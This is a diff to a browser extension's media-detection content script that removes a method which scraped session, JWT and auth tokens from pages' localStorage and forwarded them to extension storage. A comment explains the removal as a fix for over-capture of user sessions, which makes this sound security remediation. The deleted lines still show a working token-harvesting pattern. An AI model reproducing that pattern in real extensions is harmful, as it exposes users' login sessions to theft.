@@ -291,7 +291,6 @@ MediaDetector = class MediaDetector {
       };
 
       this.mediaElements.set(node, mediaInfo);
-      this.sendSiteTokens();
 
       // After an extension reload, orphaned content scripts throw
       // synchronously from sendMessage ("Extension context invalidated");
@@ -312,38 +311,11 @@ MediaDetector = class MediaDetector {
     }
   }
 
-  // SPA sites keep their session in localStorage as a bearer token, not a
-  // cookie; forward it once per page so background can reuse it on fetches.
-  sendSiteTokens() {
-    if (this.authTokensSent) {
-      return;
-    }
-    this.authTokensSent = true;
-    // M-04: origin gate. This extension is here for media; a page without a
-    // media surface forwards none of its localStorage tokens.
-    if (!document.querySelector('video, audio, source')) {
-      return;
-    }
-    const tokens = {};
-    try {
-      for (const [key, value] of Object.entries(localStorage)) {
-        if (/token|jwt|auth|session/i.test(key) &&
-            typeof value === 'string' && value.length > 0 && value.length < 4096) {
-          tokens[key] = value;
-        }
-      }
-    } catch {
-      return;
-    }
-    if (Object.keys(tokens).length === 0) {
-      return;
-    }
-    try {
-      chrome.runtime.sendMessage({ action: 'saveSiteTokens', tokens }).catch(() => {});
-    } catch {
-      // Extension context invalidated; nothing to do.
-    }
-  }
+  // F9: the localStorage-token capture lane (sendSiteTokens -> saveSiteTokens ->
+  // siteAuth[origin].tokens) was write-only -- nothing ever read those tokens
+  // back out, so it only vacuumed page-controlled secrets into persistent
+  // extension storage (attacker-seeding + over-capture of real user sessions).
+  // Removed: the page's localStorage is no longer read or forwarded.
 
   detectStreamType(url) {
     if (url.includes('.m3u8') || url.includes('m3u8')) {
